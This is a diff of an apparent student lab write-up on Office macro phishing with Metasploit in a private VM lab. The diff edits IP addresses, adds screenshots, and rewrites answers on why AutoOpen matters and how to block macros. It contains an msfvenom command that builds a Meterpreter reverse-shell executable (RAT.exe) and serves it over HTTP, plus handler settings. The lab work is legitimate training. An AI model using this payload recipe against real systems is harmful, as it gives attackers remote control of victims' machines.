@@ -5,10 +5,13 @@
 Document your environment before starting the tasks (Windows 10 VM on Proxmox, champuser/admin access, Kali/attack VM with Metasploit, network connectivity between the two).
  
 ```bash
-ping -c 4 10.0.17.53
+ping 10.0.17.53
+ping 10.0.17.37
 ```
  
 <img width="413" height="98" alt="image" src="https://github.com/user-attachments/assets/c80377bf-30fc-4707-9a73-cb8ec5970d48" />
+
+<img width="414" height="123" alt="image" src="https://github.com/user-attachments/assets/6fb62c91-7ed7-431f-8233-f5ce05050b25" />
 
 ```bash
 msfconsole -v
@@ -105,7 +108,7 @@ End Sub
 ### Generate the payload and serve it over HTTP
  
 ```bash
-msfvenom -p windows/meterpreter/reverse_tcp LHOST=<10.0.17.53> LPORT=<6000> -f exe -o RAT.exe
+msfvenom -p windows/meterpreter/reverse_tcp LHOST=<10.0.17.37> LPORT=<6000> -f exe -o RAT.exe
 python3 -m http.server 8000 
 ```
  
@@ -164,14 +167,17 @@ set LHOST <ATTACK_VM_IP>
 set LPORT <PORT>
 run
 ```
-<img width="" height="" alt="image" src="" />
+<img width="325" height="121" alt="image" src="https://github.com/user-attachments/assets/aa4222a9-bb0f-4c97-8b20-e4bd514fcd26" />
 
 ### Questions to Answer
  
 1. Why is the "AutoOpen" macro name significant?
-   `AutoOpen` is one of a small set of reserved Word macro names that the application recognizes and executes automatically on document open — it isn't just a label, it's a hook into an event trigger. Any other macro name would sit inert until the user manually ran it via View > Macros, which almost never happens in a real phishing scenario. Naming it `AutoOpen` is what turns "open an attachment" into "run attacker code," collapsing the required victim interaction down to opening the file and clicking "Enable Content."
+
+`AutoOpen` is one of the reserved Word macro names that the application recognizes and executes automatically on document open. Any other macro name would sit until the user manually ran it, which would never happens in a real phishing scenario. Naming it `AutoOpen` is what turns "open an attachment" into "run code," collapsing the required victim interaction down to opening the file and clicking "Enable Content."
+
 2. What defensive measures can organizations implement to block macro-based attacks?
-   Disable macros from the internet by default via Group Policy (Office blocks macros in files carrying the Mark of the Web unless explicitly unblocked); restrict execution to macros signed by a trusted, organization-approved certificate; enable Attack Surface Reduction rules that block Office apps from creating child processes or writing executable content; filter macro-enabled attachments (.docm, .xlsm) at the email gateway; deploy EDR that flags the `XMLHTTP`/`ADODB.Stream`/`WScript.Shell` combination as suspicious behavior; and run regular phishing-awareness training so users are less likely to enable content on an unexpected document.
+
+Disable macros from the internet by default via Group Policy, restrict execution to macros signed by a trusted certificate, filter macro enabled attachments at the email gateway, and run regular phishing-awareness training so users are less likely to enable content on an unexpected document.
 ---
  
 ## Task 2: Backdoor an Executable (25 pts)
